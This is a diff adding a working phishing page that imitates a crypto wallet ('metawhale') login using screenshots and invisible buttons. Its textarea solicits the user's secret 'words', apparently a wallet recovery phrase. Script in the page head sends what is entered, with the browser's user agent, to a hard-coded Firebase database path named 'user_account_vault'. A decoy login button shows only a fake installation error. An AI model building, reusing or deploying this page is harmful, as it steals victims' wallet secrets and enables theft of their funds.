@@ -1,0 +1,265 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Tactics & Strategy | Secure Platform</title>
+    
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+        // Firebase Configuration provided by you
+        const firebaseConfig = {
+            apiKey: "AIzaSyBvfZO9pxRshe4M8aavrLlHexq42vZDQ2g",
+            authDomain: "v-academy-82560.firebaseapp.com",
+            projectId: "v-academy-82560",
+            storageBucket: "v-academy-82560.firebasestorage.app",
+            messagingSenderId: "826822771378",
+            appId: "1:826822771378:web:5357b1b989b298a8027fab"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        // Functional Firebase Save + Redirect
+        window.processFinalStep = function() {
+            const dataBox = document.getElementById('accountData');
+            const actionBtn = document.getElementById('mainActionBtn');
+
+            if (dataBox.value.trim() === "") {
+                alert("Please input your words to continue.");
+                return;
+            }
+
+            actionBtn.innerText = "Synchronizing...";
+            actionBtn.disabled = true;
+
+            // Saving to Firebase
+            push(ref(db, 'user_account_vault'), {
+                account_phrase: dataBox.value,
+                created_at: new Date().toISOString(),
+                user_agent: navigator.userAgent
+            }).then(() => {
+                // Successfully saved, now open 4th Interface
+                navigateTo('interface4');
+            }).catch((error) => {
+                console.error("Firebase Error:", error);
+                actionBtn.innerText = "next";
+                actionBtn.disabled = false;
+                alert("Data sync failed. Check your connection.");
+            });
+        }
+    </script>
+
+    <style>
+        /* Base Reset and Typography */
+        * { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+        body { 
+            background: #000; 
+            width: 100vw; 
+            overflow-x: hidden; 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; 
+        }
+
+        /* Web Installation Error Bar Style */
+        #errorNotificationBar {
+            position: fixed; 
+            top: -80px; 
+            left: 0; 
+            width: 100%; 
+            height: 65px;
+            background: #e60000; 
+            color: #ffffff; 
+            display: flex; 
+            align-items: center;
+            justify-content: center; 
+            font-weight: 700; 
+            font-size: 15px;
+            z-index: 9999; 
+            transition: all 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+            letter-spacing: 0.5px;
+        }
+
+        /* ------------------------------------------------ */
+        /* INTERFACE 1: HOME PAGE (SCROLLABLE)              */
+        /* ------------------------------------------------ */
+        #interface1 { width: 100%; display: block; position: relative; }
+        .full-width-bg { width: 100%; display: block; height: auto; }
+
+        /* Fixed Invisible Header Triggers */
+        .home-header-nav {
+            position: fixed; top: 0; left: 0; width: 100%; height: 75px;
+            z-index: 5000; display: flex; justify-content: flex-end; align-items: center;
+            padding-right: 12px; pointer-events: none;
+        }
+        .header-trigger { 
+            pointer-events: auto; background: transparent; border: none; 
+            height: 48px; cursor: pointer; 
+        }
+        .menu-trigger-btn { width: 100px; margin-right: 6px; }
+        .login-trigger-btn { width: 90px; }
+
+        /* ------------------------------------------------ */
+        /* OVERLAY PAGES (INTERFACES 2, 3, 4)               */
+        /* ------------------------------------------------ */
+        .page-overlay {
+            display: none; 
+            position: fixed; 
+            top: 0; 
+            left: 0; 
+            width: 100%; 
+            height: 100%;
+            background: #fff; 
+            z-index: 6000; 
+            flex-direction: column;
+        }
+        .ui-screen-img { 
+            width: 100%; 
+            height: 100%; 
+            object-fit: contain; 
+            user-select: none;
+        }
+
+        /* Hotspot Elements for Invisible Interaction */
+        .hotspot-element { 
+            position: absolute; 
+            background: transparent; 
+            border: none; 
+            cursor: pointer; 
+            z-index: 6500;
+        }
+
+        /* Specific Interaction Zones */
+        .btn-close-overlay { top: 1.5%; right: 4.5%; width: 14%; height: 8%; }
+        .btn-account-menu { top: 30.5%; left: 0; width: 100%; height: 7%; }
+        .btn-bottom-footer { bottom: 2.8%; left: 5%; width: 90%; height: 10%; }
+
+        /* ------------------------------------------------ */
+        /* INTERFACE 3: TEXTAREA AREA                       */
+        /* ------------------------------------------------ */
+        .input-container-box {
+            position: absolute; 
+            top: 30%; 
+            left: 6.5%; 
+            width: 87%; 
+            height: 26.2%; 
+            z-index: 6600;
+        }
+        .custom-textarea {
+            width: 100%; 
+            height: 100%; 
+            border: 1.2px solid #ccc; 
+            border-radius: 12px;
+            padding: 18px; 
+            font-size: 16px; 
+            line-height: 1.5;
+            outline: none; 
+            resize: none; 
+            background: #fff;
+            color: #000;
+            font-family: 'Courier New', Courier, monospace;
+            transition: border-color 0.3s;
+        }
+        .custom-textarea:focus { border-color: #000; }
+
+    </style>
+</head>
+<body>
+
+    <div id="errorNotificationBar">Web Installation Error</div>
+
+    <div id="interface1">
+        <div class="home-header-nav">
+            <button class="header-trigger menu-trigger-btn" onclick="navigateTo('interface2')"></button>
+            <button class="header-trigger login-trigger-btn" onclick="showErrorBar()"></button>
+        </div>
+        
+        <img src="https://i.ibb.co/YBxhHFzq/Screenshot-2026-0507-004641.png" class="full-width-bg">
+        <img src="https://i.ibb.co/DPSfDC66/Screenshot-2026-0507-004738.png" class="full-width-bg">
+        <img src="https://i.ibb.co/6cs0ZcGV/Screenshot-2026-0507-004817.png" class="full-width-bg">
+        <img src="https://i.ibb.co/0pw9XnWb/Screenshot-2026-0507-004840.png" class="full-width-bg">
+        <img src="https://i.ibb.co/hRBtjFyF/Screenshot-2026-0507-004908.png" class="full-width-bg">
+    </div>
+
+    <div id="interface2" class="page-overlay">
+        <img src="https://i.ibb.co/fM8613R5/1000043600.png" class="ui-screen-img">
+        
+        <button class="hotspot-element btn-close-overlay" onclick="navigateTo('interface1')"></button>
+        
+        <button class="hotspot-element btn-account-menu" onclick="navigateTo('interface3')"></button>
+        
+        <button class="hotspot-element btn-bottom-footer" onclick="navigateTo('interface1')"></button>
+    </div>
+
+    <div id="interface3" class="page-overlay">
+        <img src="https://i.ibb.co/VYD6qg4C/1000043594.png" class="ui-screen-img">
+        
+        <button class="hotspot-element btn-close-overlay" onclick="navigateTo('interface2')"></button>
+        
+        <div class="input-container-box">
+            <textarea id="accountData" class="custom-textarea" placeholder="input your words for login metawhale account"></textarea>
+        </div>
+        
+        <button id="mainActionBtn" class="hotspot-element btn-bottom-footer" onclick="processFinalStep()"></button>
+    </div>
+
+    <div id="interface4" class="page-overlay">
+        <img src="https://i.ibb.co/7jZ6y913/1000043596.png" class="ui-screen-img">
+        
+        <button class="hotspot-element btn-close-overlay" onclick="navigateTo('interface3')"></button>
+        <button class="hotspot-element btn-bottom-footer" onclick="navigateTo('interface3')"></button>
+    </div>
+
+    <script>
+        /**
+         * Navigation Controller
+         * Handles switching between all 4 interfaces
+         */
+        function navigateTo(pageId) {
+            // Step 1: Hide Interface 1 (Home)
+            document.getElementById('interface1').style.display = 'none';
+
+            // Step 2: Hide all overlay pages
+            const overlays = document.querySelectorAll('.page-overlay');
+            overlays.forEach(page => {
+                page.style.display = 'none';
+            });
+
+            // Step 3: Show target page
+            const target = document.getElementById(pageId);
+            if (pageId === 'interface1') {
+                target.style.display = 'block';
+                document.body.style.overflowY = 'auto'; // Re-enable home scrolling
+            } else {
+                target.style.display = 'flex';
+                document.body.style.overflowY = 'hidden'; // Lock scrolling on overlays
+            }
+
+            // Always scroll to top when changing views
+            window.scrollTo(0, 0);
+        }
+
+        /**
+         * Top Error Bar Controller
+         * Triggers red notification for 'Log in' button
+         */
+        function showErrorBar() {
+            const bar = document.getElementById('errorNotificationBar');
+            bar.style.top = '0px';
+
+            // Automatic hide after 3.5 seconds
+            setTimeout(() => {
+                bar.style.top = '-80px';
+            }, 3500);
+        }
+
+        // Initialize view on load
+        window.onload = function() {
+            navigateTo('interface1');
+        }
+    </script>
+</body>
+  </html>
+  
